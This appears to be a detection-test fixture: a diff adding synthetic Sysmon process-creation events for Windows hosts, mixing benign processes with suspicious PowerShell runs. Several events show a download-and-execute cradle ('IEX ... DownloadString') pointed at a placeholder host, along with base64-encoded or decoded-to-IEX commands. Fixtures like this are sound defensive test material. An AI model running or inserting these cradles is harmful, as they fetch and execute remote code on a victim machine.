@@ -1,0 +1,455 @@
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385F-C22A-43E0-BF4C-06F5698FFBD9}" />
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <Level>4</Level>
+    <Task>1</Task>
+    <Opcode>0</Opcode>
+    <Keywords>0x8000000000000000</Keywords>
+    <TimeCreated SystemTime="2021-03-01T22:52:57.036632000Z" />
+    <EventRecordID>900001</EventRecordID>
+    <Correlation />
+    <Execution ProcessID="500" ThreadID="501" />
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>fixture-host</Computer>
+    <Security UserID="S-1-5-18" />
+  </System>
+  <EventData>
+    <Data Name="RuleName">-</Data>
+    <Data Name="UtcTime">2021-03-01 22:52:57.032</Data>
+    <Data Name="ProcessGuid">{677A4C94-4856-5043-9BAA-1192DBF97265}</Data>
+    <Data Name="ProcessId">1001</Data>
+    <Data Name="Image">C:\Fixture\powershell.exe</Data>
+    <Data Name="FileVersion">10.0.14393.206 (rs1_release.160915-0644)</Data>
+    <Data Name="Description">Windows PowerShell</Data>
+    <Data Name="Product">Microsoft® Windows® Operating System</Data>
+    <Data Name="Company">Microsoft Corporation</Data>
+    <Data Name="OriginalFileName">PowerShell.EXE</Data>
+    <Data Name="CommandLine">powershell.exe -Command [REDACTED]</Data>
+    <Data Name="CurrentDirectory">C:\Fixture\</Data>
+    <Data Name="User">LAB\fixture_user</Data>
+    <Data Name="LogonGuid">{9B63C5A8-D772-56BA-AB5C-978DE9F3DAAF}</Data>
+    <Data Name="LogonId">0x351db1</Data>
+    <Data Name="TerminalSessionId">2</Data>
+    <Data Name="IntegrityLevel">High</Data>
+    <Data Name="Hashes">MD5=00000000000000000000000000000000,SHA256=0000000000000000000000000000000000000000000000000000000000000000</Data>
+    <Data Name="ParentProcessGuid">{92A76709-8FFC-52E5-9DF4-BD0E04230D01}</Data>
+    <Data Name="ParentProcessId">801</Data>
+    <Data Name="ParentImage">C:\Fixture\explorer.exe</Data>
+    <Data Name="ParentCommandLine">explorer.exe [REDACTED]</Data>
+  </EventData>
+</Event>
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385F-C22A-43E0-BF4C-06F5698FFBD9}" />
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <Level>4</Level>
+    <Task>1</Task>
+    <Opcode>0</Opcode>
+    <Keywords>0x8000000000000000</Keywords>
+    <TimeCreated SystemTime="2021-03-01T22:53:00.070572800Z" />
+    <EventRecordID>900002</EventRecordID>
+    <Correlation />
+    <Execution ProcessID="500" ThreadID="501" />
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>fixture-host</Computer>
+    <Security UserID="S-1-5-18" />
+  </System>
+  <EventData>
+    <Data Name="RuleName">-</Data>
+    <Data Name="UtcTime">2021-03-01 22:53:00.064</Data>
+    <Data Name="ProcessGuid">{AC4662B0-66E7-5563-8CFC-591EF9CA139F}</Data>
+    <Data Name="ProcessId">1002</Data>
+    <Data Name="Image">C:\Fixture\explorer.exe</Data>
+    <Data Name="FileVersion">10.0.14393.4169 (rs1_release.210107-1130)</Data>
+    <Data Name="Description">Windows Explorer</Data>
+    <Data Name="Product">Microsoft® Windows® Operating System</Data>
+    <Data Name="Company">Microsoft Corporation</Data>
+    <Data Name="OriginalFileName">EXPLORER.EXE</Data>
+    <Data Name="CommandLine">explorer.exe -Command [REDACTED]</Data>
+    <Data Name="CurrentDirectory">C:\Fixture\</Data>
+    <Data Name="User">LAB\fixture_user</Data>
+    <Data Name="LogonGuid">{E12B995C-EC83-58B2-BE00-B1F7C44F5172}</Data>
+    <Data Name="LogonId">0x351db1</Data>
+    <Data Name="TerminalSessionId">2</Data>
+    <Data Name="IntegrityLevel">High</Data>
+    <Data Name="Hashes">MD5=00000000000000000000000000000000,SHA256=0000000000000000000000000000000000000000000000000000000000000000</Data>
+    <Data Name="ParentProcessGuid">{63F77D49-C93F-51F7-B8E1-2A90D1D6F95E}</Data>
+    <Data Name="ParentProcessId">802</Data>
+    <Data Name="ParentImage">C:\Fixture\svchost.exe</Data>
+    <Data Name="ParentCommandLine">svchost.exe [REDACTED]</Data>
+  </EventData>
+</Event>
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385F-C22A-43E0-BF4C-06F5698FFBD9}" />
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <Level>4</Level>
+    <Task>1</Task>
+    <Opcode>0</Opcode>
+    <Keywords>0x8000000000000000</Keywords>
+    <TimeCreated SystemTime="2021-03-01T22:53:05.588515700Z" />
+    <EventRecordID>900003</EventRecordID>
+    <Correlation />
+    <Execution ProcessID="500" ThreadID="501" />
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>fixture-host</Computer>
+    <Security UserID="S-1-5-18" />
+  </System>
+  <EventData>
+    <Data Name="RuleName">-</Data>
+    <Data Name="UtcTime">2021-03-01 22:53:05.583</Data>
+    <Data Name="ProcessGuid">{5EDAC801-C795-55EC-B2EB-C257740B90B5}</Data>
+    <Data Name="ProcessId">1003</Data>
+    <Data Name="Image">C:\Fixture\splunk-admon.exe</Data>
+    <Data Name="FileVersion">8.0.2</Data>
+    <Data Name="Description">Active Directory monitor</Data>
+    <Data Name="Product">splunk Application</Data>
+    <Data Name="Company">Splunk Inc.</Data>
+    <Data Name="OriginalFileName">splunk-admon.exe</Data>
+    <Data Name="CommandLine">splunk-admon.exe -Command [REDACTED]</Data>
+    <Data Name="CurrentDirectory">C:\Fixture\</Data>
+    <Data Name="User">LAB\fixture_user</Data>
+    <Data Name="LogonGuid">{63D852BC-69C5-5810-ACB2-9B982953A9B7}</Data>
+    <Data Name="LogonId">0x3e7</Data>
+    <Data Name="TerminalSessionId">0</Data>
+    <Data Name="IntegrityLevel">System</Data>
+    <Data Name="Hashes">MD5=00000000000000000000000000000000,SHA256=0000000000000000000000000000000000000000000000000000000000000000</Data>
+    <Data Name="ParentProcessGuid">{E90546A7-954E-54B5-B0C7-49E1FACC193E}</Data>
+    <Data Name="ParentProcessId">803</Data>
+    <Data Name="ParentImage">C:\Fixture\splunkd.exe</Data>
+    <Data Name="ParentCommandLine">splunkd.exe [REDACTED]</Data>
+  </EventData>
+</Event>
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385F-C22A-43E0-BF4C-06F5698FFBD9}" />
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <Level>4</Level>
+    <Task>1</Task>
+    <Opcode>0</Opcode>
+    <Keywords>0x8000000000000000</Keywords>
+    <TimeCreated SystemTime="2021-03-01T22:53:21.497798200Z" />
+    <EventRecordID>900004</EventRecordID>
+    <Correlation />
+    <Execution ProcessID="500" ThreadID="501" />
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>fixture-host</Computer>
+    <Security UserID="S-1-5-18" />
+  </System>
+  <EventData>
+    <Data Name="RuleName">-</Data>
+    <Data Name="UtcTime">2021-03-01 22:53:21.495</Data>
+    <Data Name="ProcessGuid">{513A70C5-76EF-554E-B524-9B6BBB11E8BC}</Data>
+    <Data Name="ProcessId">1004</Data>
+    <Data Name="Image">C:\Fixture\powershell.exe</Data>
+    <Data Name="FileVersion">10.0.14393.206 (rs1_release.160915-0644)</Data>
+    <Data Name="Description">Windows PowerShell</Data>
+    <Data Name="Product">Microsoft® Windows® Operating System</Data>
+    <Data Name="Company">Microsoft Corporation</Data>
+    <Data Name="OriginalFileName">PowerShell.EXE</Data>
+    <Data Name="CommandLine">powershell.exe IEX (New-Object Net.WebClient).DownloadString('https://redacted.invalid/payload')</Data>
+    <Data Name="CurrentDirectory">C:\Fixture\</Data>
+    <Data Name="User">LAB\fixture_user</Data>
+    <Data Name="LogonGuid">{87BC5319-8469-578A-A72D-5CEA36225D73}</Data>
+    <Data Name="LogonId">0x351db1</Data>
+    <Data Name="TerminalSessionId">2</Data>
+    <Data Name="IntegrityLevel">High</Data>
+    <Data Name="Hashes">MD5=00000000000000000000000000000000,SHA256=0000000000000000000000000000000000000000000000000000000000000000</Data>
+    <Data Name="ParentProcessGuid">{24AB93BA-1F98-53D3-A33C-4C295F694D3D}</Data>
+    <Data Name="ParentProcessId">804</Data>
+    <Data Name="ParentImage">C:\Fixture\cmd.exe</Data>
+    <Data Name="ParentCommandLine">cmd.exe [REDACTED]</Data>
+  </EventData>
+</Event>
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385F-C22A-43E0-BF4C-06F5698FFBD9}" />
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <Level>4</Level>
+    <Task>1</Task>
+    <Opcode>0</Opcode>
+    <Keywords>0x8000000000000000</Keywords>
+    <TimeCreated SystemTime="2021-03-01T22:53:22.095942700Z" />
+    <EventRecordID>900005</EventRecordID>
+    <Correlation />
+    <Execution ProcessID="500" ThreadID="501" />
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>fixture-host</Computer>
+    <Security UserID="S-1-5-18" />
+  </System>
+  <EventData>
+    <Data Name="RuleName">-</Data>
+    <Data Name="UtcTime">2021-03-01 22:53:22.093</Data>
+    <Data Name="ProcessGuid">{BC74D516-1CEE-5F95-B8A9-EC2E031C229E}</Data>
+    <Data Name="ProcessId">1005</Data>
+    <Data Name="Image">C:\Fixture\powershell.exe</Data>
+    <Data Name="FileVersion">10.0.14393.206 (rs1_release.160915-0644)</Data>
+    <Data Name="Description">Windows PowerShell</Data>
+    <Data Name="Product">Microsoft® Windows® Operating System</Data>
+    <Data Name="Company">Microsoft Corporation</Data>
+    <Data Name="OriginalFileName">PowerShell.EXE</Data>
+    <Data Name="CommandLine">powershell.exe -Command [REDACTED]</Data>
+    <Data Name="CurrentDirectory">C:\Fixture\</Data>
+    <Data Name="User">LAB\fixture_user</Data>
+    <Data Name="LogonGuid">{BFB15495-E1A2-59C7-9D64-11D53DBAEC56}</Data>
+    <Data Name="LogonId">0x351db1</Data>
+    <Data Name="TerminalSessionId">2</Data>
+    <Data Name="IntegrityLevel">High</Data>
+    <Data Name="Hashes">MD5=00000000000000000000000000000000,SHA256=0000000000000000000000000000000000000000000000000000000000000000</Data>
+    <Data Name="ParentProcessGuid">{FB7792DD-8F8F-5647-875A-EDB0E8649660}</Data>
+    <Data Name="ParentProcessId">805</Data>
+    <Data Name="ParentImage">C:\Fixture\powershell.exe</Data>
+    <Data Name="ParentCommandLine">powershell.exe [REDACTED]</Data>
+  </EventData>
+</Event>
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385F-C22A-43E0-BF4C-06F5698FFBD9}" />
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <Level>4</Level>
+    <Task>1</Task>
+    <Opcode>0</Opcode>
+    <Keywords>0x8000000000000000</Keywords>
+    <TimeCreated SystemTime="2021-03-01T22:53:27.638275700Z" />
+    <EventRecordID>900006</EventRecordID>
+    <Correlation />
+    <Execution ProcessID="500" ThreadID="501" />
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>fixture-host</Computer>
+    <Security UserID="S-1-5-18" />
+  </System>
+  <EventData>
+    <Data Name="RuleName">-</Data>
+    <Data Name="UtcTime">2021-03-01 22:53:27.635</Data>
+    <Data Name="ProcessGuid">{BCC7108C-3D3A-5F7B-86BC-916D28FC3B46}</Data>
+    <Data Name="ProcessId">1006</Data>
+    <Data Name="Image">C:\Fixture\powershell.exe</Data>
+    <Data Name="FileVersion">10.0.14393.206 (rs1_release.160915-0644)</Data>
+    <Data Name="Description">Windows PowerShell</Data>
+    <Data Name="Product">Microsoft® Windows® Operating System</Data>
+    <Data Name="Company">Microsoft Corporation</Data>
+    <Data Name="OriginalFileName">PowerShell.EXE</Data>
+    <Data Name="CommandLine">powershell.exe IEX (New-Object Net.WebClient).DownloadString('https://redacted.invalid/payload')</Data>
+    <Data Name="CurrentDirectory">C:\Fixture\</Data>
+    <Data Name="User">LAB\fixture_user</Data>
+    <Data Name="LogonGuid">{1324E846-6616-518E-83C2-D1EB45DEE980}</Data>
+    <Data Name="LogonId">0x351db1</Data>
+    <Data Name="TerminalSessionId">2</Data>
+    <Data Name="IntegrityLevel">High</Data>
+    <Data Name="Hashes">MD5=00000000000000000000000000000000,SHA256=0000000000000000000000000000000000000000000000000000000000000000</Data>
+    <Data Name="ParentProcessGuid">{F99CCAB2-1BD2-545B-9F40-9932D82683DA}</Data>
+    <Data Name="ParentProcessId">806</Data>
+    <Data Name="ParentImage">C:\Fixture\powershell.exe</Data>
+    <Data Name="ParentCommandLine">powershell.exe [REDACTED]</Data>
+  </EventData>
+</Event>
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385F-C22A-43E0-BF4C-06F5698FFBD9}" />
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <Level>4</Level>
+    <Task>1</Task>
+    <Opcode>0</Opcode>
+    <Keywords>0x8000000000000000</Keywords>
+    <TimeCreated SystemTime="2021-03-01T22:55:40.373540600Z" />
+    <EventRecordID>900007</EventRecordID>
+    <Correlation />
+    <Execution ProcessID="500" ThreadID="501" />
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>fixture-host</Computer>
+    <Security UserID="S-1-5-18" />
+  </System>
+  <EventData>
+    <Data Name="RuleName">-</Data>
+    <Data Name="UtcTime">2021-03-01 22:55:40.370</Data>
+    <Data Name="ProcessGuid">{E25EF554-C552-5FD4-B47F-6F8DE3A2BDD7}</Data>
+    <Data Name="ProcessId">1007</Data>
+    <Data Name="Image">C:\Fixture\powershell.exe</Data>
+    <Data Name="FileVersion">10.0.14393.206 (rs1_release.160915-0644)</Data>
+    <Data Name="Description">Windows PowerShell</Data>
+    <Data Name="Product">Microsoft® Windows® Operating System</Data>
+    <Data Name="Company">Microsoft Corporation</Data>
+    <Data Name="OriginalFileName">PowerShell.EXE</Data>
+    <Data Name="CommandLine">powershell.exe [Convert]::FromBase64String('[REDACTED_BASE64]') IEX</Data>
+    <Data Name="CurrentDirectory">C:\Fixture\</Data>
+    <Data Name="User">LAB\fixture_user</Data>
+    <Data Name="LogonGuid">{F5FC7BD1-EC6D-52B6-AC08-83FAF444429B}</Data>
+    <Data Name="LogonId">0x351db1</Data>
+    <Data Name="TerminalSessionId">2</Data>
+    <Data Name="IntegrityLevel">High</Data>
+    <Data Name="Hashes">MD5=00000000000000000000000000000000,SHA256=0000000000000000000000000000000000000000000000000000000000000000</Data>
+    <Data Name="ParentProcessGuid">{4DFB25F7-7BBF-570B-A10A-2C157EDF6392}</Data>
+    <Data Name="ParentProcessId">807</Data>
+    <Data Name="ParentImage">C:\Fixture\powershell.exe</Data>
+    <Data Name="ParentCommandLine">powershell.exe [REDACTED]</Data>
+  </EventData>
+</Event>
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385F-C22A-43E0-BF4C-06F5698FFBD9}" />
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <Level>4</Level>
+    <Task>1</Task>
+    <Opcode>0</Opcode>
+    <Keywords>0x8000000000000000</Keywords>
+    <TimeCreated SystemTime="2021-03-01T22:55:41.792423800Z" />
+    <EventRecordID>900008</EventRecordID>
+    <Correlation />
+    <Execution ProcessID="500" ThreadID="501" />
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>fixture-host</Computer>
+    <Security UserID="S-1-5-18" />
+  </System>
+  <EventData>
+    <Data Name="RuleName">-</Data>
+    <Data Name="UtcTime">2021-03-01 22:55:41.780</Data>
+    <Data Name="ProcessGuid">{313BD079-5D1C-5865-B22A-1986A7B10261}</Data>
+    <Data Name="ProcessId">1008</Data>
+    <Data Name="Image">C:\Fixture\wsmprovhost.exe</Data>
+    <Data Name="FileVersion">10.0.14393.4169 (rs1_release.210107-1130)</Data>
+    <Data Name="Description">Host process for WinRM plug-ins</Data>
+    <Data Name="Product">Microsoft® Windows® Operating System</Data>
+    <Data Name="Company">Microsoft Corporation</Data>
+    <Data Name="OriginalFileName">wsmprovhost.exe</Data>
+    <Data Name="CommandLine">wsmprovhost.exe -Command [REDACTED]</Data>
+    <Data Name="CurrentDirectory">C:\Fixture\</Data>
+    <Data Name="User">LAB\fixture_user</Data>
+    <Data Name="LogonGuid">{D8774645-1798-55DE-925E-A2B6F3EE465D}</Data>
+    <Data Name="LogonId">0x5001929</Data>
+    <Data Name="TerminalSessionId">0</Data>
+    <Data Name="IntegrityLevel">High</Data>
+    <Data Name="Hashes">MD5=00000000000000000000000000000000,SHA256=0000000000000000000000000000000000000000000000000000000000000000</Data>
+    <Data Name="ParentProcessGuid">{26C8E6FC-CB27-5FFF-AAA5-3A9DB4B06625}</Data>
+    <Data Name="ParentProcessId">808</Data>
+    <Data Name="ParentImage">C:\Fixture\svchost.exe</Data>
+    <Data Name="ParentCommandLine">svchost.exe [REDACTED]</Data>
+  </EventData>
+</Event>
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385F-C22A-43E0-BF4C-06F5698FFBD9}" />
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <Level>4</Level>
+    <Task>1</Task>
+    <Opcode>0</Opcode>
+    <Keywords>0x8000000000000000</Keywords>
+    <TimeCreated SystemTime="2021-03-02T16:52:20.287878200Z" />
+    <EventRecordID>900009</EventRecordID>
+    <Correlation />
+    <Execution ProcessID="500" ThreadID="501" />
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>fixture-host</Computer>
+    <Security UserID="S-1-5-18" />
+  </System>
+  <EventData>
+    <Data Name="RuleName">-</Data>
+    <Data Name="UtcTime">2021-03-02 16:52:20.285</Data>
+    <Data Name="ProcessGuid">{BBCE1CA3-CD5C-52C9-9469-6ACBCC9E9B23}</Data>
+    <Data Name="ProcessId">1009</Data>
+    <Data Name="Image">C:\Fixture\powershell.exe</Data>
+    <Data Name="FileVersion">10.0.14393.206 (rs1_release.160915-0644)</Data>
+    <Data Name="Description">Windows PowerShell</Data>
+    <Data Name="Product">Microsoft® Windows® Operating System</Data>
+    <Data Name="Company">Microsoft Corporation</Data>
+    <Data Name="OriginalFileName">PowerShell.EXE</Data>
+    <Data Name="CommandLine">powershell.exe -enc [REDACTED_BASE64] -NoProfile</Data>
+    <Data Name="CurrentDirectory">C:\Fixture\</Data>
+    <Data Name="User">LAB\fixture_user</Data>
+    <Data Name="LogonGuid">{673F969A-C5EC-5ECA-8A1B-CE02745D85A6}</Data>
+    <Data Name="LogonId">0x351db1</Data>
+    <Data Name="TerminalSessionId">2</Data>
+    <Data Name="IntegrityLevel">High</Data>
+    <Data Name="Hashes">MD5=00000000000000000000000000000000,SHA256=0000000000000000000000000000000000000000000000000000000000000000</Data>
+    <Data Name="ParentProcessGuid">{848DB55C-F122-54F5-9FED-F4EBB9BCA04B}</Data>
+    <Data Name="ParentProcessId">809</Data>
+    <Data Name="ParentImage">C:\Fixture\powershell.exe</Data>
+    <Data Name="ParentCommandLine">powershell.exe [REDACTED]</Data>
+  </EventData>
+</Event>
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385F-C22A-43E0-BF4C-06F5698FFBD9}" />
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <Level>4</Level>
+    <Task>1</Task>
+    <Opcode>0</Opcode>
+    <Keywords>0x8000000000000000</Keywords>
+    <TimeCreated SystemTime="2021-03-02T16:52:23.509808800Z" />
+    <EventRecordID>900010</EventRecordID>
+    <Correlation />
+    <Execution ProcessID="500" ThreadID="501" />
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>fixture-host</Computer>
+    <Security UserID="S-1-5-18" />
+  </System>
+  <EventData>
+    <Data Name="RuleName">-</Data>
+    <Data Name="UtcTime">2021-03-02 16:52:23.507</Data>
+    <Data Name="ProcessGuid">{73749F2F-A6BB-5EC7-BADD-703EA6E1A6F1}</Data>
+    <Data Name="ProcessId">1010</Data>
+    <Data Name="Image">C:\Fixture\powershell.exe</Data>
+    <Data Name="FileVersion">10.0.14393.206 (rs1_release.160915-0644)</Data>
+    <Data Name="Description">Windows PowerShell</Data>
+    <Data Name="Product">Microsoft® Windows® Operating System</Data>
+    <Data Name="Company">Microsoft Corporation</Data>
+    <Data Name="OriginalFileName">PowerShell.EXE</Data>
+    <Data Name="CommandLine">powershell.exe -EncodedCommand [REDACTED_BASE64] -NoProfile</Data>
+    <Data Name="CurrentDirectory">C:\Fixture\</Data>
+    <Data Name="User">LAB\fixture_user</Data>
+    <Data Name="LogonGuid">{A8E284C9-00E5-5800-9E85-F729B17ED332}</Data>
+    <Data Name="LogonId">0x351db1</Data>
+    <Data Name="TerminalSessionId">2</Data>
+    <Data Name="IntegrityLevel">High</Data>
+    <Data Name="Hashes">MD5=00000000000000000000000000000000,SHA256=0000000000000000000000000000000000000000000000000000000000000000</Data>
+    <Data Name="ParentProcessGuid">{AF984179-C1FB-5C40-BD70-28861D60C334}</Data>
+    <Data Name="ParentProcessId">810</Data>
+    <Data Name="ParentImage">C:\Fixture\powershell.exe</Data>
+    <Data Name="ParentCommandLine">powershell.exe [REDACTED]</Data>
+  </EventData>
+</Event>
+<Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+  <System>
+    <Provider Name="Microsoft-Windows-Sysmon" Guid="{5770385F-C22A-43E0-BF4C-06F5698FFBD9}" />
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <Level>4</Level>
+    <Task>1</Task>
+    <Opcode>0</Opcode>
+    <Keywords>0x8000000000000000</Keywords>
+    <TimeCreated SystemTime="2021-03-01T22:52:57.036632000Z" />
+    <EventRecordID>900011</EventRecordID>
+    <Correlation />
+    <Execution ProcessID="500" ThreadID="501" />
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>fixture-host</Computer>
+    <Security UserID="S-1-5-18" />
+  </System>
+  <EventData>
+    <Data Name="RuleName">-</Data>
+    <Data Name="UtcTime">2021-03-01 22:52:57.032</Data>
+    <Data Name="ProcessGuid">{7F4AEB12-BE10-51A2-B6B8-2DF54CF9D5AB}</Data>
+    <Data Name="ProcessId">1011</Data>
+    <Data Name="Image">C:\Fixture\powershell.exe</Data>
+    <Data Name="FileVersion">10.0.14393.206 (rs1_release.160915-0644)</Data>
+    <Data Name="Description">Windows PowerShell</Data>
+    <Data Name="Product">Microsoft® Windows® Operating System</Data>
+    <Data Name="Company">Microsoft Corporation</Data>
+    <Data Name="OriginalFileName">PowerShell.EXE</Data>
+    <Data Name="CommandLine">powershell.exe -Command [REDACTED]</Data>
+    <Data Name="User">LAB\fixture_user</Data>
+    <Data Name="LogonGuid">{E399B976-28DF-5B27-B639-E6BF5A367BCC}</Data>
+    <Data Name="LogonId">0x351db1</Data>
+    <Data Name="TerminalSessionId">2</Data>
+  </EventData>
+</Event>
